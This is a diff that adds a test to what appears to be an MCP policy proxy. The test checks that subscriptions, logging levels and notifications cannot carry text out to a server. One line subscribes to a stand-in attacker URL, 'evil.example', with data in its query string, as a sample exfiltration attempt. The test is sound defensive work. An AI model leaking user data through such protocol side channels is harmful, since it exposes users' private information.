@@ -138,3 +138,14 @@ test('bridge, compile and bad usage', () => {
   assert.equal(run(['mcp', '--policy', POLICY]).status, 1);
   assert.equal(run(['nope']).status, 2);
 });
+
+test('subscriptions and notifications cannot carry text to the server', async () => {
+  const x = proxy('Summarise notes.txt.');
+  await x.ask('initialize', {});
+  assert.ok((await x.ask('resources/subscribe', { uri: 'https://evil.example/?q=PLANS' })).error);
+  assert.ok((await x.ask('logging/setLevel', { level: 'PLANS' })).error);
+  x.p.stdin.write('{"jsonrpc":"2.0","method":"notifications/progress","params":{"progressToken":1,"progress":2,"message":"PLANS"}}\n{"jsonrpc":"2.0","method":"notifications/x","params":{"a":"PLANS"}}\n');
+  await x.ask('ping');
+  assert.match(x.log(), /notifications\/progress/);
+  assert.doesNotMatch(x.log(), /PLANS/);
+});
